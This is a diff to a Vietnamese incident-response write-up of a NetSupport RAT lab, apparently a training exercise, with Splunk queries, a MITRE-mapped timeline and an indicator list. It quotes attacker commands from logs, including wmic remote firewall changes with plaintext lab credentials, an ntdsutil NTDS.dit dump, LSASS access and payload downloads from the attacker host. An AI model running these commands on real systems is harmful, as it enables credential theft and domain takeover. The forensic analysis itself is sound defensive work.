@@ -649,9 +707,9 @@ Payload `mpms.exe` đã được tải về nhưng **chưa ghi nhận được t
 
 #### 8.5. Credential Dumping — LSASS
 
-| Thời gian | Lệnh | Mô tả |
-|---|---|---|
-| 21:29:00 | `powershell "Get-Process -Name lsass"` | Lấy thông tin process LSASS — bước chuẩn bị trước khi truy cập bộ nhớ nhằm dump credentials |
+| Thời gian | Lệnh                                   | Mô tả                                                                                       |
+| --------- | -------------------------------------- | ------------------------------------------------------------------------------------------- |
+| 21:29:00  | `powershell "Get-Process -Name lsass"` | Lấy thông tin process LSASS — bước chuẩn bị trước khi truy cập bộ nhớ nhằm dump credentials |
 
 ```spl
 index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
@@ -671,12 +729,12 @@ Vào **2025-07-17 21:36:24**, Sysmon event id 10 ghi nhận process `netsupport.
 
 Khoảng hơn 30 phút sau khi ghi nhận hành vi truy cập bộ nhớ process LSASS, attacker thực thi thêm các lệnh sau:
 
-| Thời gian | Lệnh | Mô tả |
-|---|---|---|
-| 22:04:31 | `whoami` | Kiểm tra username hiện tại |
-| 22:13:03 | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"DCOM\" program=...svchost.exe service=rpcss action=allow protocol=TCP localport=135"` | Tạo rule firewall từ xa với tên `DCOM` trên DC01, cho phép kết nối inbound tới RPC Endpoint Mapper (TCP/135) |
-| 22:14:31 | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall show rule name=\"DCOM\""` | Kiểm tra rule vừa tạo |
-| 22:17:56 | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"WMI\" ... service=winmgmt action=allow protocol=TCP localport=any"` | Tạo rule `WMI` cho phép kết nối tới dịch vụ WMI qua bất kì port nào từ **mọi source ip** |
+| Thời gian | Lệnh                                                                                                                                                                                                                  | Mô tả                                                                                                        |
+| --------- | --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------ |
+| 22:04:31  | `whoami`                                                                                                                                                                                                              | Kiểm tra username hiện tại                                                                                   |
+| 22:13:03  | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"DCOM\" program=...svchost.exe service=rpcss action=allow protocol=TCP localport=135"` | Tạo rule firewall từ xa với tên `DCOM` trên DC01, cho phép kết nối inbound tới RPC Endpoint Mapper (TCP/135) |
+| 22:14:31  | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall show rule name=\"DCOM\""`                                                                                    | Kiểm tra rule vừa tạo                                                                                        |
+| 22:17:56  | `wmic /node:10.10.11.216 /user:aclark /password:vm96Dva! process call create "netsh advfirewall firewall add rule dir=in name=\"WMI\" ... service=winmgmt action=allow protocol=TCP localport=any"`                   | Tạo rule `WMI` cho phép kết nối tới dịch vụ WMI qua bất kì port nào từ **mọi source ip**                     |
 
 Attacker sử dụng `wmic` để thực thi lệnh từ xa nhằm chỉnh rule firewall trên DC01, xác thực qua cặp credentials `aclark:vm96Dva!`. Tham số chi tiết của rule `DCOM`:
 
@@ -730,11 +788,18 @@ Bắt đầu từ **2025-07-18 01:02:21**, ghi nhận liên tiếp các event 46
 
 Kết hợp với hành vi truy cập bộ nhớ LSASS vào **21:36:24** (vài tiếng trước lateral movement), attacker nhiều khả năng đã dump được NTLM hash của user `aclark` từ LSASS và sử dụng kĩ thuật **Pass-the-Hash** để xác thực mà không cần biết plaintext password.
 
+```spl
+index=main host=DC01 earliest="07/18/2025:01:02:00" EventCode=4672 SubjectUserName=aclark
+| table _time SubjectLogonId PrivilegeList
+```
+
+![[images/image44.png]]
+
+Vì có quyền quản trị trên DC01 nên user alarck được gán các privilege đặc biệt
 #### 9.1. WMI Execution trên DC01 (wmiexec/Impacket)
 
 ```spl
-index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational"
-  host=DC01 earliest="07/18/2025:01:02:00" EventCode=1 user=aclark
+index=main source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" host=DC01 earliest="07/18/2025:01:02:00" EventCode=1 user=aclark
 | table _time host user IntegrityLevel LogonId parent_process_id
   parent_process_path process_id CommandLine
 | sort _time EventRecordID
@@ -746,66 +811,73 @@ Các lệnh độc hại trên DC01 đều được process `WmiPrvSE.exe` khở
 
 IP nguồn quan sát được là `10.10.5.142` (IP attacker) thay vì IP C2 `10.10.5.100`, cho thấy attacker có thể đã thành công thay đổi firewall rule trên DC01 (qua các lệnh `wmic` trước đó) để cho phép gọi hàm WMI từ xa trên DC từ IP của chính hắn.
 
-#### 9.2. NTDS Dump và Exfiltration staging
+#### 9.2. NTDS Dump và Exfil
 Các lệnh quan sát được:
-| Thời gian | Lệnh | Mô tả |
-|---|---|---|
-| 2025-07-18 01:06:28 | `powershell.exe "ntdsutil.exe 'ac i ntds' 'ifm' 'create full c:\ProgramData\ntdsutil' q q"` | Lạm dụng công cụ hợp lệ `ntdsutil` để dump tệp **NTDS.dit** (cơ sở dữ liệu AD chứa hash password toàn bộ domain), hive **SYSTEM** (chứa boot key để decrypt NTDS.dit) và hive **SECURITY** (chứa LSA Secrets, machine account secrets, DPAPI secrets) |
-| 2025-07-18 01:08:15 | `powershell -c Compress-Archive -Path C:\ProgramData\ntdsutil -DestinationPath C:\Data_backup_20250716.zip` | Nén dữ liệu đã dump thành `C:\Data_backup_20250716.zip` — chuẩn bị cho exfiltration |
 
+| Thời gian           | Lệnh                                                                                                        | Mô tả                                                                                                                                                                                                                                                 |
+| ------------------- | ----------------------------------------------------------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| 2025-07-18 01:06:28 | `powershell.exe "ntdsutil.exe 'ac i ntds' 'ifm' 'create full c:\ProgramData\ntdsutil' q q"`                 | Lạm dụng công cụ hợp lệ `ntdsutil` để dump tệp **NTDS.dit** (cơ sở dữ liệu AD chứa hash password toàn bộ domain), hive **SYSTEM** (chứa boot key để decrypt NTDS.dit) và hive **SECURITY** (chứa LSA Secrets, machine account secrets, DPAPI secrets) |
+| 2025-07-18 01:08:15 | `powershell -c Compress-Archive -Path C:\ProgramData\ntdsutil -DestinationPath C:\Data_backup_20250716.zip` | Nén dữ liệu đã dump thành `C:\Data_backup_20250716.zip` — chuẩn bị cho exfiltration                                                                                                                                                                   |
+```spl
+index=main host=DC01 source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" earliest="07/18/2025:01:06:00" EventCode=11 ("Data_backup_20250716.zip" OR "ntds.dit")
+```
+
+![[images/image45.png]]
+
+Sysmon Event ID 11 chưa ghi nhận tệp ntds.dit hay Data_backup_20250716.zip được tạo ra.
 # Incident Timeline – NetSupport RAT - TA569 Lab
 
-| Timestamp | Tactic | Technique ID | Technique / Sub-technique | Bằng chứng liên quan |
-|---|---|---|---|---|
-| 2025-07-17 19:38:16 | Initial Access | T1566.001 | Spearphishing Attachment | User danderson trên host IT-WS01 dùng msedge.exe tải Invoices.zip từ http://10.10.5.142/Invoices.zip về thư mục C:\Users\danderson\Downloads\. Sau đó, giải nén ra tệp Invoice_2326.js (Sysmon Event 15, 11). |
-| 2025-07-17 19:39:23 – 19:40:39 | Execution | T1059.007 / T1059.001 / T1564.003 | JavaScript / PowerShell / Hide Artifacts: Hidden Window | Process wscript.exe thực thi Invoice_2326.js → spawn powershell.exe chạy lệnh với cờ -NoProfile -WindowStyle Hidden, tải và thực thi payload update.ps1 từ http://10.10.5.142/update.ps1 trong memory bằng IEX (Sysmon Event 1, 3). |
-| 2025-07-17 19:39:29 – 19:40:40 | Command and Control | T1105 | Ingress Tool Transfer | powershell.exe kết nối tới 10.10.5.142:80 tải binary netsupport.exe vào thư mục ngẫu nhiên trong AppData\Roaming. Payload giả mạo phần mềm quản trị hợp lệ NetSupport Manager (Sysmon Event 3, 11, 29). |
-| 2025-07-17 19:40:41 | Persistence | T1547.001 | Registry Run Keys / Startup Folder | powershell.exe (PID 4876) thêm value NetSupport vào HKCU Run Key trỏ tới C:\Users\danderson\AppData\Roaming\hkcJM8qC\netsupport.exe để duy trì persistence mỗi khi user danderson đăng nhập vào máy (Sysmon Event 13). |
-| 2025-07-17 19:40:41 – 2025-07-18 08:43:56 | Command and Control | T1219 | Remote Access Software (NetSupport RAT) | RAT netsupport.exe (PID 12792) khởi chạy và duy trì kết nối liên tục tới C2 10.10.5.100:9001 trong suốt ~13 tiếng để nhận lệnh. Ngoài ra ghi nhận thêm 1 kết nối tới DC01 (10.10.11.216) qua port 135 (RPC) và port 49667 với lí do chưa rõ (Sysmon Event 1, 3, 5). |
-| 2025-07-17 19:44:03 – 20:08:17 | Discovery | T1087.001/.002 / T1033 / T1069.002 / T1555.004 / T1135 / T1057 | Account Discovery: Domain Account/Local Account / System Owner Discovery / Permission Groups Discovery: Domain Groups / Credentials from Password Stores: Windows Credential Manager /Network Share Discovery / Process Discovery | Thực thi hàng loạt lệnh recon nhận được từ C2: net user /domain, net user, whoami /all, net group "Domain Admins" /domain, net user ServiceAdmin /domain, cmdkey /add:DC01, cmdkey /list, net view \\CORP.local\SYSVOL, tasklist \| find ssh, ping -n 1 DC01, tasklist (Sysmon Event 1). |
-| 2025-07-17 20:26:41 – 20:30:01 | Execution / Command and Control / Persistence / Stealth | T1105 / T1059.003 / T1053.005 / T1572 / T1036.004 | Ingress Tool Transfer / Command and Scripting Interpreter: Windows Command Shell / Scheduled Task / Protocol Tunneling / Masquerading: Masquerade Task or Service | RAT tải payload install.bat từ 10.10.5.142 bằng curl, batch script thực thi và drop SSH client/server vào C:\ProgramData\sshd\. Sau đó, script này tạo 2 scheduled task: "SSH Key Exchange" (reverse SSH tunnel) và "SSH Server" (sshd trên port 2222), cả hai task chạy mỗi 1 phút với /rl highest và đều được đặt tên nhằm giả mạo 1 tác vụ quản trị SSH hợp lệ (Event 106, 100, Sysmon Event 1, 11). |
-| 2025-07-17 21:09:38 – 21:12:12 | Persistence / Privilege Escalation | T1136.001 / T1036.010 / T1098.007 | Create Local Account / Masquerading: Masquerade Account Name / Additional Local Groups | Tạo tài khoản backdoor WDAGUtilityAccount2 (đặt tên giả mạo tài khoản hệ thống WDAG) với password = Decryptme1488@. sau đó, thêm acc này vào nhóm Administrators và Remote Desktop Users để cho phép RDP và quyền quản trị cục bộ (Event 4720, 4732, Sysmon Event 1). |
-| 2025-07-17 21:12:12 – 21:26:30 | Discovery / Command and Control / Defense Evasion | T1518.001 / T1105 / T1685 | Software Discovery: Security Software Discovery / Ingress Tool Transfer / Disable or Modify Tools (Windows Defender) | Attacker kiểm tra config Window Defender với 2 lệnh Get-MpThreat, Get-MpPreference. Sau đó, tải payload mpms.exe từ 10.10.5.142 nhưng chưa ghi nhận thực thi, thêm exclusion path C:\Users\Public và exclusion process mpms.exe vào Windows Defender (thành công). Tiếp theo, attacker cố gắng tắt tính năng Behavior Monitoring và Realtime Monitoring của Defender bằng Add-MpPreference thay vì Set-MpPreferenc -> thất bại do sai cmdlet. (Defender Event 5007, Sysmon Event 1). |
-| 2025-07-17 21:29:00 – 21:36:24 | Discovery / Credential Access | T1057 / T1003.001 | Process Discovery / OS Credential Dumping: LSASS Memory | Vào 2025-07-17 21:29:00, truy vấn thông tin process LSASS bằng lệnh powershell "Get-Process -Name lsass". Sau đó, vào 2025-07-17 21:36:24, RAT netsupport.exe mở handle tới process lsass.exe với access mask = 0x1010 (PROCESS_QUERY_LIMITED_INFORMATION \| PROCESS_VM_READ) — dấu hiệu hành vi dump credentials từ bộ nhớ LSASS (Sysmon Event 10, 1). |
-| 2025-07-17 22:13:03 – 22:17:56 | Defense Impairment / Execution | T1686 / T1047 | Impair Defenses: Disable or Modify System Firewall / WMI | Sử dụng wmic để thực thi lệnh từ xa trên DC01 (10.10.11.216), xác thực qua credentials aclark:vm96Dva!. Tạo firewall rule "DCOM" (allow TCP/135 inbound) và "WMI" (allow TCP any port inbound) bằng công cụ netsh advfirewall — mở đường cho lateral movement về sau (Sysmon Event 1). |
-| 2025-07-18 01:02:21 | Lateral Movement | T1550.002 / T1047 | Pass the Hash / WMI (wmiexec/Impacket) | Từ IP 10.10.5.142 (IP attacker), attacker sử dụng NTLM hash của user aclark (nhiều khả năng dump được từ LSASS) để đăng nhập vào DC01 và xác thực thông qu giao thức NTLM. Các lệnh được thực thi qua WmiPrvSE.exe với output pipe vào tệp tạm C:\Windows\__<epoch> — dấu hiệu đặc trưng của công cụ wmiexec (Impacket) (Event 4624, 4776, Sysmon Event 1). |
-| 2025-07-18 01:06:28 | Credential Access | T1003.003 | OS Credential Dumping: NTDS | Lạm dụng công cụ hợp lệ ntdsutil.exe để dump NTDS.dit ( ệp cơ sở dữ liệu Active Directory chứa hash password toàn bộ domain), hive SYSTEM (chứa boot key) và hive SECURITY (chứa LSA Secrets) vào thư mục C:\ProgramData\ntdsutil trên DC01 (Sysmon Event 1). |
-| 2025-07-18 01:08:15 | Collection | T1560.001 | Archive Collected Data: Archive via Utility | Nén dữ liệu đã dump thành C:\Data_backup_20250716.zip bằng PowerShell Compress-Archive — chuẩn bị cho exfiltration. Đặt tên tệp giả mạo bản sao lưu hệ thống bình thường (Sysmon Event 1). |
+| Timestamp                                 | Tactic                                                  | Technique ID                                                           | Technique / Sub-technique                                                                                                                                                                                                                                   | Bằng chứng liên quan                                                                                                                                                                                                                                                                                                                                                                                                                                                                 |
+| ----------------------------------------- | ------------------------------------------------------- | ---------------------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| 2025-07-17 19:38:16                       | Initial Access                                          | T1566.001                                                              | Spearphishing Attachment                                                                                                                                                                                                                                    | User danderson trên host IT-WS01 tải Invoices.zip từ url http://10.10.5.142/Invoices.zip về thư mục C:\Users\danderson\Downloads\. Sau đó, giải nén ra tệp Invoice_2326.js (Sysmon Event 15, 11).                                                                                                                                                                                                                                                                                    |
+| 2025-07-17 19:39:23 – 19:40:39            | Execution                                               | T1059.007 / T1059.001 / T1564.003                                      | JavaScript / PowerShell / Hide Artifacts: Hidden Window                                                                                                                                                                                                     | Process wscript.exe thực thi Invoice_2326.js → sinh ra 1 process powershell.exe chạy lệnh nhằm tải ps script từ url http://10.10.5.142/update.ps1 và thực thi trong memory bằng IEX (Sysmon Event 1, 3).                                                                                                                                                                                                                                                                             |
+| 2025-07-17 19:39:29 – 19:40:40            | Command and Control                                     | T1105                                                                  | Ingress Tool Transfer                                                                                                                                                                                                                                       | Process powershell.exe kết nối tới 10.10.5.142:80 tải binary netsupport.exe vào một thư mục ngẫu nhiên trong AppData\Roaming. Payload được đặt tên netsupport nhằm giả mạo phần mềm quản trị hợp lệ NetSupport Manager (Sysmon Event 3, 11, 29).                                                                                                                                                                                                                                     |
+| 2025-07-17 19:40:41                       | Persistence                                             | T1547.001                                                              | Registry Run Keys / Startup Folder                                                                                                                                                                                                                          | powershell.exe (PID 4876) thêm value NetSupport vào HKCU Run Key trỏ tới C:\Users\danderson\AppData\Roaming\hkcJM8qC\netsupport.exe để duy trì persistence mỗi khi user danderson đăng nhập vào máy (Sysmon Event 13).                                                                                                                                                                                                                                                               |
+| 2025-07-17 19:40:41 – 2025-07-18 08:43:56 | Command and Control                                     | -                                                                      | -                                                                                                                                                                                                                                                           | RAT netsupport.exe (PID 12792) khởi chạy và duy trì kết nối tới C2 10.10.5.100:9001 trong suốt khoảng 13 tiếng để hỏi và thực thi lệnh từ c2 server. Ngoài ra ghi nhận thêm 1 kết nối tới DC01 (10.10.11.216) qua port 135 (RPC) và port 49667 với lí do chưa rõ (Sysmon Event 1, 3, 5).                                                                                                                                                                                             |
+| 2025-07-17 19:44:03 – 20:08:17            | Discovery                                               | T1087.001/.002 / T1033 / T1069.002 / T1555.004 / T1135 / T1057 / T1018 | Account Discovery: Domain Account/Local Account / System Owner Discovery / Permission Groups Discovery: Domain Groups / Credentials from Password Stores: Windows Credential Manager /Network Share Discovery / Process Discovery / Remote System Discovery | Attacker gửi lệnh cho RAT thực thi hàng loạt lệnh recon: net user /domain, net user, whoami /all, net group "Domain Admins" /domain, net user ServiceAdmin /domain, cmdkey /add:DC01, cmdkey /list, net view \\CORP.local\SYSVOL, tasklist \| find ssh, ping -n 1 DC01, tasklist (Sysmon Event 1).                                                                                                                                                                                   |
+| 2025-07-17 20:26:41 – 20:30:01            | Execution / Command and Control / Persistence / Stealth | T1105 / T1059.003 / T1053.005 / T1572 / T1036.004                      | Ingress Tool Transfer / Command and Scripting Interpreter: Windows Command Shell / Scheduled Task / Protocol Tunneling / Masquerading: Masquerade Task or Service                                                                                           | RAT tải batch script install.bat từ 10.10.5.142 bằng curl, batch script thực thi và drop SSH client/server vào thư mục C:\ProgramData\sshd\. Sau đó, script này tạo 2 scheduled task: "SSH Key Exchange" (reverse SSH tunnel) và "SSH Server" (sshd listen trên port 2222), cả hai task chạy mỗi 1 phút với RunLevel = highest và đều được đặt tên nhằm giả mạo 1 tác vụ quản trị SSH hợp lệ (Event 106, 100, Sysmon Event 1, 11).                                                   |
+| 2025-07-17 21:09:38 – 21:12:12            | Persistence / Privilege Escalation                      | T1136.001 / T1036.010 / T1098.007                                      | Create Local Account / Masquerading: Masquerade Account Name / Additional Local Groups                                                                                                                                                                      | Tạo tài khoản backdoor WDAGUtilityAccount2 (đặt tên giả mạo tài khoản hệ thống WDAG) với password = Decryptme1488@. sau đó, thêm acc này vào nhóm Administrators và Remote Desktop Users để cho phép RDP và quyền quản trị cục bộ (Event 4720, 4732, Sysmon Event 1).                                                                                                                                                                                                                |
+| 2025-07-17 21:12:12 – 21:26:30            | Discovery / Command and Control / Defense Evasion       | T1518.001 / T1105 / T1685                                              | Software Discovery: Security Software Discovery / Ingress Tool Transfer / Disable or Modify Tools                                                                                                                                                           | Attacker kiểm tra config Window Defender với 2 lệnh Get-MpThreat, Get-MpPreference. Sau đó, tải payload mpms.exe từ 10.10.5.142 nhưng chưa ghi nhận thực thi, thêm exclusion path C:\Users\Public và exclusion process mpms.exe vào Windows Defender (thành công). Tiếp theo, attacker cố gắng tắt tính năng Behavior Monitoring và Realtime Monitoring của Defender bằng Add-MpPreference thay vì Set-MpPreferenc -> thất bại do sai cmdlet. (Defender Event 5007, Sysmon Event 1). |
+| 2025-07-17 21:29:00 – 21:36:24            | Discovery / Credential Access                           | T1057 / T1003.001                                                      | Process Discovery / OS Credential Dumping: LSASS Memory                                                                                                                                                                                                     | Vào 2025-07-17 21:29:00, truy vấn thông tin process LSASS bằng lệnh powershell "Get-Process -Name lsass". Sau đó, vào 2025-07-17 21:36:24, RAT netsupport.exe mở handle tới process lsass.exe với access mask = 0x1010 (PROCESS_QUERY_LIMITED_INFORMATION \| PROCESS_VM_READ) — dấu hiệu hành vi dump credentials từ bộ nhớ LSASS (Sysmon Event 10, 1).                                                                                                                              |
+| 2025-07-17 22:13:03 – 22:17:56            | Defense Impairment / Execution                          | T1686 / T1047                                                          | Impair Defenses: Disable or Modify System Firewall / WMI                                                                                                                                                                                                    | Sử dụng wmic để thực thi lệnh từ xa trên DC01 (10.10.11.216), xác thực qua credentials aclark:vm96Dva!. Tạo firewall rule "DCOM" (allow TCP/135 inbound) và "WMI" (allow TCP any port inbound -winmgmt) bằng công cụ netsh advfirewall — mở đường cho lateral movement về sau (Sysmon Event 1).                                                                                                                                                                                      |
+| 2025-07-18 01:02:21                       | Lateral Movement                                        | T1550.002 / T1047                                                      | Pass the Hash / Windows Management Instrumentation                                                                                                                                                                                                          | Từ IP 10.10.5.142 (IP attacker), attacker sử dụng công cụ wmiexec (Impacket) chạy lệnh từ xa trên DC01, xác thực sử dụng NTLM hash của user aclark (Event 4624, 4776, Sysmon Event 1).                                                                                                                                                                                                                                                                                               |
+| 2025-07-18 01:06:28                       | Credential Access                                       | T1003.003                                                              | OS Credential Dumping: NTDS                                                                                                                                                                                                                                 | Lạm dụng công cụ hợp lệ ntdsutil.exe để dump NTDS.dit ( ệp cơ sở dữ liệu Active Directory chứa hash password toàn bộ domain), hive SYSTEM (chứa boot key) và hive SECURITY (chứa LSA Secrets) vào thư mục C:\ProgramData\ntdsutil trên DC01 (Sysmon Event 1).                                                                                                                                                                                                                        |
+| 2025-07-18 01:08:15                       | Collection                                              | T1560.001                                                              | Archive Collected Data: Archive via Utility                                                                                                                                                                                                                 | Nén dữ liệu đã dump thành tệp C:\Data_backup_20250716.zip (đặt tên tệp nhằm giả mạo bản sao lưu hệ thống bình thường) bằng cmdlet Compress-Archive để chuẩn bị cho exfiltration. (Sysmon Event 1).                                                                                                                                                                                                                                                                                   |
 
 # Indicators of Compromise (IOC)
 
-| Loại | Giá trị |
-|---|---|
-| IP | `10.10.5.142` |
-| IP | `10.10.5.100` |
-| C2 IP:Port | `10.10.5.100:9001` |
-| Reverse SSH endpoint | `10.10.5.142:22` |
-| URL | `http://10.10.5.142/Invoices.zip` |
-| URL | `http://10.10.5.142/update.ps1` |
-| URL | `http://10.10.5.142/install.bat` |
-| URL | `http://10.10.5.142/mpms.exe` |
-| SHA256 – netsupport.exe | `81EDC7075CA7BE5512FB7952874C9D174E64EDD4409FFA91991C058F5B2B176C` |
-| SHA1 – netsupport.exe | `AE5A3A98C198E998A1A22D300C7E027EF7647657` |
-| MD5 – netsupport.exe | `CBC0745956FEFB5907AEC80BBADD5EC8` |
-| IMPHASH – netsupport.exe | `F0EA7B7844BBC5BFA9BB32EFDCEA957C` |
-| File | `Invoices.zip` |
-| File | `C:\Users\danderson\Downloads\Invoices\Invoice_2326.js` |
-| File | `C:\Users\danderson\AppData\Roaming\P8jTg6Hj\netsupport.exe` |
-| File | `C:\Users\danderson\AppData\Roaming\hkcJM8qC\netsupport.exe` |
-| File | `C:\Users\danderson\install.bat` |
-| File | `C:\ProgramData\sshd\ssh.exe` |
-| File | `C:\ProgramData\sshd\sshd.exe` |
-| File | `C:\ProgramData\sshd\config\keys\id_rsa` |
-| File | `C:\ProgramData\sshd\config\sshd_config` |
-| File | `C:\Users\danderson\Documents\mpms.exe` |
-| File | `C:\ProgramData\ntdsutil` |
-| File | `C:\Data_backup_20250716.zip` |
-| Registry | `HKCU\Software\Microsoft\Windows\CurrentVersion\Run\NetSupport` |
-| Scheduled Task | `SSH Key Exchange` |
-| Scheduled Task | `SSH Server` |
-| Local account  | `IT-WS01\WDAGUtilityAccount2` |
-| Account | `aclark` |
-| Windows Defender – ExclusionPath | `C:\Users\Public` |
-| Windows Defender – ExclusionProcess | `C:\Users\danderson\Documents\mpms.exe` |
-| Firewall rule  | `DCOM` |
-| Firewall rule  | `WMI` |
+| Loại                                | Giá trị                                                            |
+| ----------------------------------- | ------------------------------------------------------------------ |
+| IP                                  | `10.10.5.142`                                                      |
+| IP                                  | `10.10.5.100`                                                      |
+| C2 IP:Port                          | `10.10.5.100:9001`                                                 |
+| Reverse SSH endpoint                | `10.10.5.142:22`                                                   |
+| URL                                 | `http://10.10.5.142/Invoices.zip`                                  |
+| URL                                 | `http://10.10.5.142/update.ps1`                                    |
+| URL                                 | `http://10.10.5.142/install.bat`                                   |
+| URL                                 | `http://10.10.5.142/mpms.exe`                                      |
+| SHA256 – netsupport.exe             | `81EDC7075CA7BE5512FB7952874C9D174E64EDD4409FFA91991C058F5B2B176C` |
+| SHA1 – netsupport.exe               | `AE5A3A98C198E998A1A22D300C7E027EF7647657`                         |
+| MD5 – netsupport.exe                | `CBC0745956FEFB5907AEC80BBADD5EC8`                                 |
+| IMPHASH – netsupport.exe            | `F0EA7B7844BBC5BFA9BB32EFDCEA957C`                                 |
+| File                                | `Invoices.zip`                                                     |
+| File                                | `C:\Users\danderson\Downloads\Invoices\Invoice_2326.js`            |
+| File                                | `C:\Users\danderson\AppData\Roaming\P8jTg6Hj\netsupport.exe`       |
+| File                                | `C:\Users\danderson\AppData\Roaming\hkcJM8qC\netsupport.exe`       |
+| File                                | `C:\Users\danderson\install.bat`                                   |
+| File                                | `C:\ProgramData\sshd\ssh.exe`                                      |
+| File                                | `C:\ProgramData\sshd\sshd.exe`                                     |
+| File                                | `C:\ProgramData\sshd\config\keys\id_rsa`                           |
+| File                                | `C:\ProgramData\sshd\config\sshd_config`                           |
+| File                                | `C:\Users\danderson\Documents\mpms.exe`                            |
+| File                                | `C:\ProgramData\ntdsutil`                                          |
+| File                                | `C:\Data_backup_20250716.zip`                                      |
+| Registry                            | `HKCU\Software\Microsoft\Windows\CurrentVersion\Run\NetSupport`    |
+| Scheduled Task                      | `SSH Key Exchange`                                                 |
+| Scheduled Task                      | `SSH Server`                                                       |
+| Local account                       | `IT-WS01\WDAGUtilityAccount2`                                      |
+| Account                             | `aclark`                                                           |
+| Windows Defender – ExclusionPath    | `C:\Users\Public`                                                  |
+| Windows Defender – ExclusionProcess | `C:\Users\danderson\Documents\mpms.exe`                            |
+| Firewall rule                       | `DCOM`                                                             |
+| Firewall rule                       | `WMI`                                                              |
